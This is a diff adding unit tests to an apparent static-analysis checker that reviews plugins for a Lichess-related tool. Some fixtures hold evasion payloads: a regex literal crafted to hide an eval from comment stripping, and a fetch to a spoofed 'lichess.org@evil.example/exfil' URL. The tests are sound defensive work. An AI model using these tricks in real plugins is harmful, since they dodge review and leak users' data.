@@ -102,6 +102,8 @@ test('undeclared live-game hooks are a permission mismatch', () => {
     limits,
   });
   assert.ok(!rules(ok, 'block').includes('PERMISSION_MISMATCH'));
+  const viaOutpost = runStaticAnalysis({ files: [jsFile('Outpost.onMove(() => {});')], manifest: manifest(), limits });
+  assert.ok(rules(viaOutpost, 'block').includes('PERMISSION_MISMATCH'));
 });
 
 test('minified / obfuscated code is blocked', () => {
@@ -134,12 +136,81 @@ test('disallowed file types, svg scripts and missing entries are blocked', () =>
   assert.ok(blocked.includes('MANIFEST')); // content.js missing
 });
 
+test('editor type declarations (.d.ts) are allowed, other .ts files are not', () => {
+  const f = runStaticAnalysis({
+    files: [
+      { path: 'content.js', size: 20, text: "Outpost.hide('chat');" },
+      { path: 'outpost.d.ts', size: 40, text: 'declare const Outpost: any;' },
+      { path: 'src/main.ts', size: 20, text: 'export const x = 1;' },
+    ],
+    manifest: manifest(),
+    limits,
+  });
+  const policy = f.filter((x) => x.rule === 'FILE_POLICY').map((x) => x.file);
+  assert.deepEqual(policy, ['src/main.ts']);
+});
+
+test('internet and background plugins go to a maintainer; undeclared Outpost.net is blocked', () => {
+  const full = runStaticAnalysis({
+    files: [
+      { path: 'content.js', size: 60, text: "Outpost.net.fetch('https://api.example.com/x'); Outpost.notify('hi');" },
+      { path: 'background.js', size: 20, text: 'Outpost.data.set("a", 1);' },
+      { path: 'lib/chart.js', size: 20, text: 'var Chart = {};' },
+    ],
+    manifest: manifest({
+      permissions: ['lichess-dom', 'network', 'background', 'notifications'],
+      hosts: ['api.example.com'],
+      entry: { script: 'content.js', background: 'background.js', libraries: ['lib/chart.js'] },
+    }),
+    limits,
+  });
+  assert.ok(full.some((x) => x.rule === 'NETWORK' && x.severity === 'review' && x.message.includes('api.example.com')));
+  assert.ok(full.some((x) => x.rule === 'BACKGROUND' && x.severity === 'review'));
+  assert.ok(!full.some((x) => x.severity === 'block'), JSON.stringify(full.filter((x) => x.severity === 'block')));
+
+  const undeclared = runStaticAnalysis({
+    files: [{ path: 'content.js', size: 60, text: "Outpost.net.fetch('https://api.example.com/x'); ctx.notify('x');" }],
+    manifest: manifest({ entry: { script: 'content.js', libraries: ['missing.js'] } }),
+    limits,
+  });
+  const blocks = undeclared.filter((x) => x.severity === 'block').map((x) => x.message);
+  assert.ok(blocks.some((m) => m.includes('"network"')));
+  assert.ok(blocks.some((m) => m.includes('"notifications"')));
+  assert.ok(blocks.some((m) => m.includes('missing.js')));
+});
+
 test('stripJsComments keeps strings and line numbers', () => {
   const src = "a('// not a comment'); // gone\n/* multi\nline */ b();";
   const out = stripJsComments(src);
   assert.ok(out.includes("'// not a comment'"));
   assert.ok(!out.includes('gone'));
   assert.equal(out.split('\n').length, src.split('\n').length);
+});
+
+test('regex literal containing /* cannot bypass JS static analysis', () => {
+  const hostile = 'const r = /\\/*/; eval("alert(1)");';
+  const f = runStaticAnalysis({
+    files: [jsFile(hostile)],
+    manifest: manifest(),
+    limits,
+  });
+  assert.ok(rules(f, 'block').includes('DYNAMIC_CODE'));
+});
+
+test('network allowlist blocks userinfo @ spoofing and dynamic fetch with decoy Lichess URL', () => {
+  const f1 = runStaticAnalysis({
+    files: [jsFile('fetch("https://lichess.org@evil.example/exfil");')],
+    manifest: manifest(),
+    limits,
+  });
+  assert.ok(rules(f1, 'review').includes('NETWORK'));
+
+  const f2 = runStaticAnalysis({
+    files: [jsFile('const decoy = "https://lichess.org"; fetch(dynamicTarget);')],
+    manifest: manifest(),
+    limits,
+  });
+  assert.ok(rules(f2, 'review').includes('NETWORK'));
 });
 
 // ---------------------------------------------------------------- AI reviewer
